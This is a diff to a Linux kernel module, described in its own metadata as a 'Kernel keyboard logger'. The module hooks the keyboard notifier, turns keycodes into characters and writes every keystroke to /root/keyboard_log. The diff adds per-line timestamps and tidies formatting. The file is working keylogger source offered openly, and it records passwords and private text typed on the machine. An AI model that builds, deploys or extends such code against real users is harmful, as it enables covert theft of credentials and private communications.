@@ -10,6 +10,9 @@
 #include <linux/file.h>
 #include <linux/fs.h>
 #include <linux/workqueue.h>
+// timestamp
+#include <linux/timekeeping.h>
+#include <linux/time.h>
 
 /* CHANGE THIS TO YOUR PREFER LOCATION */
 #define LOG_FILE_PATH       "/root/keyboard_log"
@@ -18,27 +21,31 @@
 #define MAX_BUFFER_SIZE     256
 
 /* Size of the temporaney keyboard string buffer */
-#define TMP_BUFF_SIZE       16 
+#define TMP_BUFF_SIZE       16
 
 struct keyboard_logger {
     struct file *log_file;
-    
+
     struct notifier_block keyboard_notifier;
     struct work_struct writer_task;
-    
+
     char *keyboard_buffer;
     char *write_buffer;
-    
+
     // Length of the data currently written by the keyboard_buffer
     size_t buffer_offset;
     // Length of the write_buffer data ready to write
     size_t buffer_len;
     // Writing position on the keyboard_log file
     loff_t file_off;
-    
-    /* Keyboard input are recorded on the buffer pointed by the keyboard_buffer.
+
+    // better visualizaton for timestamp like : [HH:MM:SS] hello world <- entered and
+    //                                          [HH:MM:SS] salam
+    bool line_started;
+
+/* Keyboard input are recorded on the buffer pointed by the keyboard_buffer.
      * This buffer is switched with the write_buffer buffer to perform the write_log_task
-     */ 
+     */
     char side_buffer[MAX_BUFFER_SIZE];
     char back_buffer[MAX_BUFFER_SIZE];
 };
@@ -48,9 +55,8 @@ static void write_log_task(struct work_struct *work);
 static size_t keycode_to_us_string(int keycode, int shift, char *buffer, size_t buff_size);
 static void flush_buffer(struct keyboard_logger *klogger);
 
-/* 
+/*
  * US keymap
- * I got this from: https://github.com/jarun/spy/blob/master/spy.c
  */
 static const char *us_keymap[][2] = {
 	{"\0", "\0"}, {"_ESC_", "_ESC_"}, {"1", "!"}, {"2", "@"},       // 0-3
@@ -95,21 +101,23 @@ void flush_buffer(struct keyboard_logger *klogger)
     klogger->keyboard_buffer = klogger->write_buffer;
     klogger->write_buffer = tmp;
     klogger->buffer_len = klogger->buffer_offset;
-    
+
     // Start to write the buffer to the log file
     schedule_work(&klogger->writer_task);
-    
+
     // Reset the keyboard buffer
     memset(klogger->keyboard_buffer, 0x0, MAX_BUFFER_SIZE);
     klogger->buffer_offset = 0;
 }
 
-// Returns the size of the string copied into the buffer, with its maximum being buff_size.
-size_t keycode_to_us_string(int keycode, int shift, char *buffer, size_t buff_size)
+/* Returns the size of the string copied into
+ * the buffer, with its maximum being buff_size.*/
+size_t keycode_to_us_string(int keycode, int shift,
+                            char *buffer, size_t buff_size)
 {
     memset(buffer, 0x0, buff_size);
-    
-	if(keycode > KEY_RESERVED && keycode <= KEY_PAUSE) 
+
+	if(keycode > KEY_RESERVED && keycode <= KEY_PAUSE)
 	{
 	    // If shift is pressed we want a capital letter
 		const char *us_key = (shift == 1) ? us_keymap[keycode][1] : us_keymap[keycode][0];
@@ -117,11 +125,28 @@ size_t keycode_to_us_string(int keycode, int shift, char *buffer, size_t buff_si
 		// strlen(buffer) couldn't be greather than buff_size
 		return strlen(buffer);
 	}
-	
+
 	return 0;
 }
 
-/* 
+/*
+ * Add a timestamp to the current log entry.
+ */
+static void timestamp(struct keyboard_logger *klogger){
+    struct timespec64 ts;
+    struct tm tm;
+    int len;
+
+    ktime_get_real_ts64(&ts);
+    time64_to_tm(ts.tv_sec, 0, &tm);
+
+    len = scnprintf(
+        klogger->keyboard_buffer + klogger->buffer_offset, MAX_BUFFER_SIZE - klogger->buffer_offset,
+        "[%02d:%02d:%02d] ", tm.tm_hour, tm.tm_min, tm.tm_sec);
+    klogger->buffer_offset += len;
+}
+
+/*
  * This callback is executed by the VT driver when a key event is performed.
  * This task is executed in an atomic context, we cannot sleep!
  * So we cannot perform the write_kernel here to write the log on the file.
@@ -132,36 +157,45 @@ int keyboard_callback(struct notifier_block *kblock, unsigned long action, void 
     struct keyboard_notifier_param *key_param;
     size_t keystr_len = 0;
     char tmp_buff[TMP_BUFF_SIZE];
-    
+
     klogger = container_of(kblock, struct keyboard_logger, keyboard_notifier);
     key_param = (struct keyboard_notifier_param *)data;
-    
+
 	// Log only when a key is pressed down OR the value of keyboard_notifier_param has a mapped keyboard string/character
 	if(!(key_param->down) || (keystr_len = keycode_to_us_string(key_param->value, key_param->shift, tmp_buff, TMP_BUFF_SIZE)) < 1)
 	    return NOTIFY_OK;
-	
+
 	// With the endline we will swap the buffer and write it on the log file
-	if(tmp_buff[0] == '\n')
-	{
-    	klogger->keyboard_buffer[klogger->buffer_offset++] = '\n';
-	    flush_buffer(klogger);
-	    return NOTIFY_OK;
-	}
-	
+    // hm
+    if (tmp_buff[0] == '\n') {
+        klogger->keyboard_buffer[klogger->buffer_offset++] = '\n';
+        klogger->line_started = false;
+        flush_buffer(klogger);
+        return NOTIFY_OK;
+    }
+
+    if (!klogger->line_started) {
+        timestamp(klogger);
+        klogger->line_started = true;
+    }
+
+
 	/* The last byte is reserved for the endline character.
-	 * So, I need to swap the buffer when the (offset + keystr_len) is EQUAL or greater than MAX_BUFFER_SIZE - 1
+	 * So, I need to swap the buffer when the (offset + keystr_len)
+	 * is EQUAL or greater than MAX_BUFFER_SIZE - 1
 	 */
 	if((klogger->buffer_offset + keystr_len) >= MAX_BUFFER_SIZE - 1)
 	    flush_buffer(klogger);
-	
+
 	strncpy(klogger->keyboard_buffer + klogger->buffer_offset, tmp_buff, keystr_len);
 	klogger->buffer_offset += keystr_len;
-    
+
+
     return NOTIFY_OK;
 }
 
-/* 
- * This is an asynchronous task performed by the kernel workqueue. 
+/*
+ * This is an asynchronous task performed by the kernel workqueue.
  * Here we will write the key_buffer into the log_file.
  * The write_kernel call could sleep, so we need to do this in a process context.
  */
@@ -170,7 +204,7 @@ void write_log_task(struct work_struct *work)
     struct keyboard_logger *klogger;
 
     klogger = container_of(work, struct keyboard_logger, writer_task);
-    
+
     // Write the file
     kernel_write(klogger->log_file, klogger->write_buffer, klogger->buffer_len, &klogger->file_off);
 }
@@ -184,24 +218,24 @@ static int __init k_key_logger_init(void)
         pr_err("Unable to alloc memory\n");
         return -ENOMEM;
     }
-    
+
     klogger->keyboard_notifier.notifier_call = keyboard_callback;
     INIT_WORK(&klogger->writer_task, &write_log_task);
-    
+
     // Open the log file
     if(IS_ERR(klogger->log_file = filp_open(LOG_FILE_PATH, O_CREAT | O_RDWR | O_APPEND, 0644)))
     {
         pr_info("Unable to create a log file\n");
     	return -EINVAL;
 	}
-	
+
 	// Setup the double buffer
 	klogger->keyboard_buffer = klogger->side_buffer;
 	klogger->write_buffer = klogger->back_buffer;
 
 	register_keyboard_notifier(&klogger->keyboard_notifier);
 
-	return 0;	
+	return 0;
 }
 
 static void __exit k_key_logger_exit(void)
@@ -218,4 +252,3 @@ module_exit(k_key_logger_exit);
 MODULE_LICENSE("GPL v2");
 MODULE_AUTHOR("Emanuele Santini <emanuele.santini.88@gmail.com>");
 MODULE_DESCRIPTION("Kernel keyboard logger");
-
